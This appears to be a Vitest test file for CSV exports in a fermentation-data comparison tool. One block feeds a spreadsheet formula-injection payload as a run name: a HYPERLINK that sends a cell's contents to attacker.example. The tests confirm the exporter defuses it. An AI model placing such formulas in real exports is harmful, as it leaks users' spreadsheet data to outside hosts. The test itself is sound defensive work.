@@ -1,0 +1,510 @@
+// @vitest-environment happy-dom
+import { describe, expect, it } from 'vitest';
+import { comparisonRequestFixture, comparisonResponseFixture } from '@/__tests__/fixtures/run';
+import {
+  FIXTURE_ACQUISITION_ID,
+  fixtureDescriptor,
+  fixtureOrigin,
+} from '@/lib/validation/__tests__/series-fixtures';
+import type { SeriesDescriptor } from '@/lib/validation/series.schema';
+import { alignmentRequestFields, parseCompareAlignment } from '../lib/compare-alignment';
+import type { CohortPanel } from '../lib/compare-cohort';
+import { cohortBundleCsv, cohortBundleLongCsv, cohortPanelCsv } from '../lib/compare-export';
+import { comparisonShareUrl, parseComparisonSnapshot } from '../lib/comparison-provenance';
+
+const RUN_A_ID = 'aaaaaaaa-aaaa-4aaa-8aaa-aaaaaaaaaaaa';
+const RUN_B_ID = 'bbbbbbbb-bbbb-4bbb-8bbb-bbbbbbbbbbbb';
+const ACQUISITION_B_ID = 'bbbbbbbb-bbbb-4bbb-8bbb-bbbbbbbbbbbc';
+const SOURCE_B_ID = 'bbbbbbbb-bbbb-4bbb-8bbb-bbbbbbbbbbbd';
+const TITER_A_ID = `acquisition-v1:${'1'.repeat(64)}`;
+const TITER_B_ID = `acquisition-v1:${'2'.repeat(64)}`;
+const ACIDITY_A_ID = `acquisition-v1:${'3'.repeat(64)}`;
+const EVENT_ID = 'eeeeeeee-eeee-4eee-8eee-eeeeeeeeeeee';
+
+const anchorView: SeriesDescriptor['view'] = {
+  frame: 'anchor_relative',
+  run_origin_ts_utc: '2026-08-24T00:00:00Z',
+  run_origin_kind: 'derived',
+  anchor_event_id: EVENT_ID,
+  anchor_event_type: 'inoculation',
+  anchor_ts_utc: '2026-08-24T00:00:00Z',
+};
+const titerA = fixtureDescriptor(RUN_A_ID, { unit_symbol: 'g/L', view: anchorView });
+const titerB = fixtureDescriptor(RUN_B_ID, {
+  unit_symbol: 'g/L',
+  acquisition: {
+    ...fixtureDescriptor(RUN_B_ID).acquisition,
+    id: ACQUISITION_B_ID,
+  },
+  view: { ...anchorView, anchor_event_id: 'eeeeeeee-eeee-4eee-8eee-eeeeeeeeeeef' },
+});
+const originA0 = { ...fixtureOrigin(0), column_name: 'titer' };
+const originA1 = { ...fixtureOrigin(1), column_name: 'titer' };
+const originB0 = { ...fixtureOrigin(0), data_source_id: SOURCE_B_ID, column_name: 'titer' };
+const acidityOrigin0 = { ...fixtureOrigin(0), column_name: 'pH' };
+const acidityOrigin1 = { ...fixtureOrigin(1), column_name: 'pH' };
+const originCell = (origin: typeof originA0) => `"${JSON.stringify(origin).replaceAll('"', '""')}"`;
+
+const TITER_PANEL = {
+  metricCode: 'titer',
+  coordinateKey: 'anchor_relative:inoculation',
+  coordinateLabel: 'Hours from inoculation',
+  canUseRunAnnotations: true,
+  code: 'titer',
+  name: 'Titer',
+  unit: 'g/L',
+  series: [
+    {
+      seriesId: TITER_A_ID,
+      acquisitionId: FIXTURE_ACQUISITION_ID,
+      descriptor: titerA,
+      seriesName: 'run_a, first',
+      runId: RUN_A_ID,
+      runName: 'run_a, first',
+      slot: 0,
+      dash: 0,
+      condition: null,
+      unit: 'g/L',
+      pointCount: 2,
+      originalPointCount: 2,
+      downsampled: false,
+      toleranceHours: 6,
+      points: [],
+      gapSpans: [],
+      assayPoints: [],
+      flaggedPoints: [],
+      samples: [
+        {
+          observationOrigin: originA0,
+          timestampUtc: '2026-08-24T00:00:00Z',
+          hours: 0,
+          timeHours: 0,
+          value: 1,
+          quality: 'good' as const,
+          gapAfter: false,
+        },
+        {
+          observationOrigin: originA1,
+          timestampUtc: '2026-08-24T12:00:00Z',
+          hours: 12,
+          timeHours: 12,
+          value: 2,
+          quality: 'good' as const,
+          gapAfter: false,
+        },
+      ],
+    },
+    {
+      seriesId: TITER_B_ID,
+      acquisitionId: ACQUISITION_B_ID,
+      descriptor: titerB,
+      seriesName: 'run_b',
+      runId: RUN_B_ID,
+      runName: 'run_b',
+      slot: 1,
+      dash: 0,
+      condition: null,
+      unit: 'g/L',
+      pointCount: 1,
+      originalPointCount: 1,
+      downsampled: false,
+      toleranceHours: 0,
+      points: [],
+      gapSpans: [],
+      assayPoints: [],
+      flaggedPoints: [],
+      samples: [
+        {
+          observationOrigin: originB0,
+          timestampUtc: '2026-08-24T00:00:00Z',
+          hours: 0,
+          timeHours: 0,
+          value: 3,
+          quality: 'good' as const,
+          gapAfter: false,
+        },
+      ],
+    },
+  ],
+  excluded: [],
+  converted: [],
+  yDomain: [0, 4] as [number, number],
+  offline: false,
+} satisfies CohortPanel;
+
+describe('cohortPanelCsv', () => {
+  it('identifies each series, unit, quality and observation origin with its frozen descriptor', () => {
+    const rows = cohortPanelCsv(TITER_PANEL, 'inoculation').split('\n');
+    expect(rows[0]).toMatch(/^# fermplot_series,"/);
+    const descriptors: unknown = JSON.parse(
+      rows[0].slice('# fermplot_series,"'.length, -1).replaceAll('""', '"')
+    );
+    expect(descriptors).toEqual([
+      { series_id: TITER_A_ID, acquisition_id: FIXTURE_ACQUISITION_ID, descriptor: titerA },
+      { series_id: TITER_B_ID, acquisition_id: ACQUISITION_B_ID, descriptor: titerB },
+    ]);
+    expect(rows[1]).toBe(
+      `coordinate_group,t_hours_from_inoculation,occurrence_at_time,"run_a, first (g/L) · ${TITER_A_ID}",${TITER_A_ID} — quality,${TITER_A_ID} — observation origin,` +
+        `run_b (g/L) · ${TITER_B_ID},${TITER_B_ID} — quality,${TITER_B_ID} — observation origin,` +
+        `${TITER_A_ID} — observation_timestamp_utc,${TITER_A_ID} — source_time_hours,` +
+        `${TITER_B_ID} — observation_timestamp_utc,${TITER_B_ID} — source_time_hours`
+    );
+    expect(rows[2]).toBe(
+      `anchor_relative:inoculation,0,1,1,good,${originCell(originA0)},3,good,${originCell(originB0)},2026-08-24T00:00:00Z,,2026-08-24T00:00:00Z,`
+    );
+  });
+
+  it('leaves a cell empty where a run had stopped, never zero', () => {
+    expect(cohortPanelCsv(TITER_PANEL, 'inoculation').split('\n')[3]).toBe(
+      `anchor_relative:inoculation,12,1,2,good,${originCell(originA1)},,,,2026-08-24T12:00:00Z,,,`
+    );
+  });
+
+  it('names each sample’s quality, so a suspect point is never handed over as ordinary', () => {
+    const flagged = {
+      ...TITER_PANEL,
+      series: [
+        {
+          ...TITER_PANEL.series[0],
+          samples: [
+            TITER_PANEL.series[0].samples[0],
+            { ...TITER_PANEL.series[0].samples[1], quality: 'suspect' as const },
+          ],
+        },
+      ],
+    } satisfies CohortPanel;
+    expect(cohortPanelCsv(flagged, 'inoculation').split('\n').slice(2)).toEqual([
+      `anchor_relative:inoculation,0,1,1,good,${originCell(originA0)},2026-08-24T00:00:00Z,`,
+      `anchor_relative:inoculation,12,1,2,suspect,${originCell(originA1)},2026-08-24T12:00:00Z,`,
+    ]);
+  });
+
+  it('retains distinct origins at the same coordinate as separate occurrences', () => {
+    const repeated = {
+      ...TITER_PANEL,
+      series: [
+        {
+          ...TITER_PANEL.series[0],
+          samples: [
+            TITER_PANEL.series[0].samples[0],
+            { ...TITER_PANEL.series[0].samples[0], observationOrigin: originA1, value: 2 },
+          ],
+        },
+      ],
+    } satisfies CohortPanel;
+    expect(cohortPanelCsv(repeated, 'inoculation').split('\n').slice(2)).toEqual([
+      `anchor_relative:inoculation,0,1,1,good,${originCell(originA0)},2026-08-24T00:00:00Z,`,
+      `anchor_relative:inoculation,0,2,2,good,${originCell(originA1)},2026-08-24T00:00:00Z,`,
+    ]);
+  });
+});
+
+const ACIDITY_PANEL = {
+  ...TITER_PANEL,
+  metricCode: 'ph',
+  code: 'ph',
+  name: 'Acidity',
+  unit: null,
+  series: [
+    {
+      ...TITER_PANEL.series[0],
+      seriesId: ACIDITY_A_ID,
+      descriptor: fixtureDescriptor(RUN_A_ID, {
+        metric_id: 'aaaaaaaa-aaaa-4aaa-8aaa-aaaaaaaaaaab',
+        view: anchorView,
+      }),
+      unit: null,
+      toleranceHours: 3,
+      samples: [
+        {
+          observationOrigin: acidityOrigin0,
+          timestampUtc: '2026-08-24T00:00:00Z',
+          hours: 0,
+          timeHours: 0,
+          value: 7,
+          quality: 'good' as const,
+          gapAfter: false,
+        },
+        {
+          observationOrigin: acidityOrigin1,
+          timestampUtc: '2026-08-24T06:00:00Z',
+          hours: 6,
+          timeHours: 6,
+          value: 6.9,
+          quality: 'good' as const,
+          gapAfter: false,
+        },
+      ],
+    },
+  ],
+  yDomain: [6, 8] as [number, number],
+} satisfies CohortPanel;
+
+const CLOCK_PANEL = {
+  ...TITER_PANEL,
+  coordinateKey: 'absolute',
+  coordinateLabel: 'UTC',
+  series: [
+    {
+      ...TITER_PANEL.series[0],
+      descriptor: fixtureDescriptor(RUN_A_ID, {
+        unit_symbol: 'g/L',
+        view: {
+          ...anchorView,
+          frame: 'absolute',
+          anchor_event_id: null,
+          anchor_event_type: null,
+          anchor_ts_utc: null,
+        },
+      }),
+      pointCount: 1,
+      originalPointCount: 1,
+      samples: [
+        {
+          observationOrigin: originA0,
+          timestampUtc: '2026-08-24T00:00:00Z',
+          hours: Date.parse('2026-08-24T00:00:00Z') / 3_600_000,
+          timeHours: Date.parse('2026-08-24T00:00:00Z') / 3_600_000,
+          value: 1,
+          quality: 'good' as const,
+          gapAfter: false,
+        },
+      ],
+    },
+  ],
+} satisfies CohortPanel;
+
+describe('the CSV time column', () => {
+  it('names the anchor the hours are measured from', () => {
+    const inductionPanel: CohortPanel = {
+      ...TITER_PANEL,
+      coordinateKey: 'anchor_relative:induction',
+      coordinateLabel: 'Hours from induction',
+      series: TITER_PANEL.series.map((series) => ({
+        ...series,
+        descriptor: {
+          ...series.descriptor,
+          view: { ...series.descriptor.view, anchor_event_type: 'induction' },
+        },
+      })),
+    };
+    expect(cohortPanelCsv(inductionPanel, 'induction').split('\n')[1]).toMatch(
+      /^coordinate_group,t_hours_from_induction,occurrence_at_time,/
+    );
+    expect(cohortBundleCsv([inductionPanel], 'induction').split('\n')[1]).toMatch(
+      /^coordinate_group,t_hours_from_induction,occurrence_at_time,/
+    );
+  });
+
+  it('writes elapsed time as hours from each run’s start', () => {
+    const rows = cohortPanelCsv(TITER_PANEL, 'elapsed').split('\n');
+
+    expect(rows[1]).toMatch(/^coordinate_group,t_hours_from_start,occurrence_at_time,/);
+    expect(rows[2].split(',')[1]).toBe(String(TITER_PANEL.series[0].samples[0].hours));
+  });
+
+  it('writes clock time as an ISO timestamp, not as hours since the epoch', () => {
+    const rows = cohortPanelCsv(CLOCK_PANEL, 'clock').split('\n');
+    expect(rows[1]).toMatch(/^coordinate_group,timestamp_utc,occurrence_at_time,/);
+    expect(rows[2]).toBe(
+      `absolute,2026-08-24T00:00:00.000Z,1,1,good,${originCell(originA0)},2026-08-24T00:00:00Z,`
+    );
+    expect(cohortBundleCsv([CLOCK_PANEL], 'clock').split('\n')[2]).toMatch(
+      /^absolute,2026-08-24T00:00:00\.000Z,1,/
+    );
+  });
+});
+
+describe('cohortBundleCsv', () => {
+  it('heads every column with the metric, its unit, run and series identity', () => {
+    expect(cohortBundleCsv([TITER_PANEL, ACIDITY_PANEL], 'inoculation').split('\n')[1]).toBe(
+      `coordinate_group,t_hours_from_inoculation,occurrence_at_time,"Titer (g/L) — run_a, first · ${TITER_A_ID}",` +
+        `${TITER_A_ID} — quality,${TITER_A_ID} — observation origin,Titer (g/L) — run_b · ${TITER_B_ID},` +
+        `${TITER_B_ID} — quality,${TITER_B_ID} — observation origin,"Acidity — run_a, first · ${ACIDITY_A_ID}",` +
+        `${ACIDITY_A_ID} — quality,${ACIDITY_A_ID} — observation origin,` +
+        `${TITER_A_ID} — observation_timestamp_utc,${TITER_A_ID} — source_time_hours,` +
+        `${TITER_B_ID} — observation_timestamp_utc,${TITER_B_ID} — source_time_hours,` +
+        `${ACIDITY_A_ID} — observation_timestamp_utc,${ACIDITY_A_ID} — source_time_hours`
+    );
+  });
+
+  it('keys rows by coordinate and occurrence across every panel, leaving gaps empty', () => {
+    const rows = cohortBundleCsv([TITER_PANEL, ACIDITY_PANEL], 'inoculation').split('\n');
+    expect(rows.slice(2)).toEqual([
+      `anchor_relative:inoculation,0,1,1,good,${originCell(originA0)},3,good,${originCell(originB0)},7,good,${originCell(acidityOrigin0)},2026-08-24T00:00:00Z,,2026-08-24T00:00:00Z,,2026-08-24T00:00:00Z,`,
+      `anchor_relative:inoculation,6,1,,,,,,,6.9,good,${originCell(acidityOrigin1)},,,,,2026-08-24T06:00:00Z,`,
+      `anchor_relative:inoculation,12,1,2,good,${originCell(originA1)},,,,,,,2026-08-24T12:00:00Z,,,,,`,
+    ]);
+  });
+});
+
+describe('cohortBundleLongCsv', () => {
+  it('exports the UTC instant and source elapsed hours beside each aligned observation', () => {
+    const [first, second] = TITER_PANEL.series;
+    const panel = {
+      ...TITER_PANEL,
+      series: [
+        {
+          ...first,
+          samples: [
+            {
+              ...first.samples[0],
+              timestampUtc: '2026-08-25T00:00:00.123456Z',
+              sourceTimeHours: 168,
+            },
+          ],
+        },
+        {
+          ...second,
+          samples: [
+            { ...second.samples[0], timestampUtc: '2026-08-27T12:00:00Z', sourceTimeHours: 144 },
+          ],
+        },
+      ],
+    };
+    const wide = cohortBundleCsv([panel], 'inoculation').split('\n');
+    expect(wide[1]).toContain(
+      `${TITER_A_ID} — observation_timestamp_utc,${TITER_A_ID} — source_time_hours`
+    );
+    expect(wide[2]).toContain('2026-08-25T00:00:00.123456Z,168,2026-08-27T12:00:00Z,144');
+    const long = cohortBundleLongCsv([panel], 'inoculation').split('\n');
+    expect(long[0]).toContain(
+      't_hours_from_inoculation,observation_timestamp_utc,source_time_hours'
+    );
+    expect(long[1]).toContain(',0,2026-08-25T00:00:00.123456Z,168,');
+    expect(long[2]).toContain(',0,2026-08-27T12:00:00Z,144,');
+  });
+
+  it('keeps repeated times, missing values and flagged quality as separate rows', () => {
+    const panel = {
+      ...TITER_PANEL,
+      series: [
+        {
+          ...TITER_PANEL.series[0],
+          samples: [
+            {
+              observationOrigin: originA0,
+              timestampUtc: '2026-08-24T00:00:00Z',
+              hours: 0,
+              timeHours: 0,
+              value: 1,
+              quality: 'suspect' as const,
+              gapAfter: false,
+            },
+            {
+              observationOrigin: originA1,
+              timestampUtc: '2026-08-24T00:00:00Z',
+              hours: 0,
+              timeHours: 0,
+              value: null,
+              quality: 'bad' as const,
+              gapAfter: true,
+            },
+          ],
+        },
+      ],
+    };
+    const rows = cohortBundleLongCsv([panel], 'induction').split('\n');
+    expect(rows).toHaveLength(3);
+    expect(rows[0]).toContain(
+      'unit,t_hours_from_induction,observation_timestamp_utc,source_time_hours,value,quality'
+    );
+    expect(rows[1]).toContain('"run_a, first"');
+    expect(rows[1]).toContain('g/L,0,2026-08-24T00:00:00Z,,1,suspect,false');
+    expect(rows[2]).toContain('g/L,0,2026-08-24T00:00:00Z,,,bad,true');
+    expect(cohortBundleLongCsv([CLOCK_PANEL], 'clock')).toContain('2026-08-24T00:00:00.000Z');
+  });
+});
+
+describe('cohort CSVs with spreadsheet-hostile names', () => {
+  const formulaName = '=HYPERLINK("https://attacker.example/?d="&A3,"Open")';
+  const [seriesA, seriesB] = TITER_PANEL.series;
+  const hostile = {
+    ...TITER_PANEL,
+    name: '-x',
+    series: [
+      {
+        ...seriesA,
+        seriesName: formulaName,
+        runName: formulaName,
+        samples: [{ ...seriesA.samples[0], value: -5 }],
+      },
+      { ...seriesB, seriesName: 'Batch\rB', runName: 'Batch\rB' },
+    ],
+  } satisfies CohortPanel;
+  const formulaCell = `'=HYPERLINK(""https://attacker.example/?d=""&A3,""Open"")`;
+
+  it('prefixes formula-leading run names and quotes a bare CR in the panel CSV', () => {
+    const rows = cohortPanelCsv(hostile, 'inoculation').split('\n');
+    expect(rows[1]).toBe(
+      `coordinate_group,t_hours_from_inoculation,occurrence_at_time,"${formulaCell} (g/L) · ${TITER_A_ID}",` +
+        `${TITER_A_ID} — quality,${TITER_A_ID} — observation origin,"Batch\rB (g/L) · ${TITER_B_ID}",` +
+        `${TITER_B_ID} — quality,${TITER_B_ID} — observation origin,` +
+        `${TITER_A_ID} — observation_timestamp_utc,${TITER_A_ID} — source_time_hours,` +
+        `${TITER_B_ID} — observation_timestamp_utc,${TITER_B_ID} — source_time_hours`
+    );
+    expect(rows[2]).toBe(
+      `anchor_relative:inoculation,0,1,-5,good,${originCell(originA0)},3,good,${originCell(originB0)},2026-08-24T00:00:00Z,,2026-08-24T00:00:00Z,`
+    );
+  });
+
+  it('prefixes a formula-leading metric name and quotes a bare CR in the bundle CSV', () => {
+    expect(cohortBundleCsv([hostile], 'inoculation').split('\n')[1]).toBe(
+      `coordinate_group,t_hours_from_inoculation,occurrence_at_time,"'-x (g/L) — ${formulaName.replaceAll('"', '""')} · ${TITER_A_ID}",` +
+        `${TITER_A_ID} — quality,${TITER_A_ID} — observation origin,"'-x (g/L) — Batch\rB · ${TITER_B_ID}",` +
+        `${TITER_B_ID} — quality,${TITER_B_ID} — observation origin,` +
+        `${TITER_A_ID} — observation_timestamp_utc,${TITER_A_ID} — source_time_hours,` +
+        `${TITER_B_ID} — observation_timestamp_utc,${TITER_B_ID} — source_time_hours`
+    );
+  });
+
+  it('prefixes run and metric names but not a negative value in the long CSV', () => {
+    const rows = cohortBundleLongCsv([hostile], 'inoculation').split('\n');
+    expect(
+      rows[1].startsWith(
+        `${RUN_A_ID},"${formulaCell}",titer,'-x,g/L,0,2026-08-24T00:00:00Z,,-5,good,`
+      )
+    ).toBe(true);
+    expect(
+      rows[2].startsWith(`${RUN_B_ID},"Batch\rB",titer,'-x,g/L,0,2026-08-24T00:00:00Z,,3,good,`)
+    ).toBe(true);
+  });
+});
+
+it('records the displayed revision map and fingerprint in comparison exports and links', () => {
+  const provenance = {
+    series_representation: 'acquisition-v1' as const,
+    input_revisions: [
+      { run_id: 'aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa', data_revision: '9007199254740993' },
+    ],
+    catalog_fingerprint: 'a'.repeat(64),
+    fingerprint: 'b'.repeat(64),
+  };
+  const csv = cohortBundleCsv([TITER_PANEL], 'inoculation', provenance);
+  expect(csv.split('\n')[0]).toContain('fermplot_provenance');
+  expect(csv.split('\n')[0]).toContain('9007199254740993');
+  const longCsv = cohortBundleLongCsv([TITER_PANEL], 'inoculation', provenance);
+  expect(longCsv.split('\n')[0]).toBe(csv.split('\n')[0]);
+  const url = comparisonShareUrl(
+    'https://example.test/analytics/compare?runs=aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa',
+    comparisonResponseFixture({
+      ...provenance,
+      request: comparisonRequestFixture({
+        quality: ['good', 'suspect', 'bad'],
+        event_anchor: 'temperature_shift',
+      }),
+    })
+  );
+  expect(new URL(url).searchParams.get('invalidated')).toBe('1');
+  expect(
+    alignmentRequestFields(parseCompareAlignment(new URL(url).searchParams.get('align')))
+  ).toEqual({ alignment: 'relative', event_anchor: 'temperature_shift' });
+  expect(parseComparisonSnapshot(new URL(url).searchParams.get('snapshot'))).toEqual({
+    series_representation: 'acquisition-v1',
+    catalog_fingerprint: 'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa',
+    fingerprint: 'bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb',
+    input_revisions: [
+      { run_id: 'aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa', data_revision: '9007199254740993' },
+    ],
+  });
+});
